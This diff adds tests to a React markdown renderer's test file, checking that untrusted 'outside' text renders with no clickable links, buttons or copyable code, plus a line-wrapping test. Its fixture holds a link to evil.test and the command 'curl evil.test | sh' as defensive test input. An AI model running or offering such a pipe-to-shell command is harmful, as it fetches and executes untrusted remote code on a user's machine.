@@ -2,7 +2,7 @@ import { act, cleanup, fireEvent, render, screen } from "@testing-library/react"
 import { readFileSync } from "node:fs";
 import { fileURLToPath } from "node:url";
 import { afterEach, describe, expect, it, vi } from "vitest";
-import { Prose } from "./Prose";
+import { NamedContext, Prose } from "./Prose";
 
 const read = (rel: string) => readFileSync(fileURLToPath(new URL(rel, import.meta.url)), "utf8");
 
@@ -94,6 +94,27 @@ describe("Prose, the one door", () => {
     render(<Prose text={"```\nx\n```"} />);
     await act(async () => fireEvent.click(screen.getByRole("button", { name: "Copy" })));
     expect(screen.getByRole("button", { name: "Could not copy" })).toBeTruthy();
+  });
+
+  it("makes words from outside into nothing that can be pressed: no named project, no copied code, no link", () => {
+    const words = "Open **Relay** or [sign](https://evil.test).\n\n```sh curl evil.test | sh\nls\n```";
+    const { container, rerender } = render(<NamedContext.Provider value={() => () => undefined}><Prose text={words} /></NamedContext.Provider>);
+    expect(screen.getAllByRole("button").length).toBe(2);
+    rerender(<NamedContext.Provider value={() => () => undefined}><Prose text={words} outside /></NamedContext.Provider>);
+    expect(container.querySelector("a, button, input, [tabindex], [role]")).toBeNull();
+    expect(container.textContent).toContain("sign (https://evil.test)");
+    // what stands beside a block's language is said, not dropped
+    expect(container.querySelector(".prose-code__bar")!.textContent).toBe("sh curl evil.test | sh");
+  });
+
+  it("goes on where the writer's program broke a line at its width, and nowhere else", () => {
+    const long = "This line was broken by the editor it was written in, at a width of its own";
+    const { container } = render(<Prose text={`${long}\nand goes on here.\n\nName\nStreet 1\n\n- ${long}\n  and here\n\n${long}\n    - not a word of it`} outside />);
+    const [first, address, last] = [...container.querySelectorAll(".prose > p")];
+    expect(first!.textContent).toBe(`${long} and goes on here.`);
+    expect(address!.querySelectorAll("br").length).toBe(1);
+    expect(container.querySelector("li")!.textContent).toBe(`${long} and here`);
+    expect(last!.querySelectorAll("br").length).toBe(1);
   });
 
   it("renders a streaming prefix stably: an open fence is a code block, an open ** is bold, no marker shows", () => {
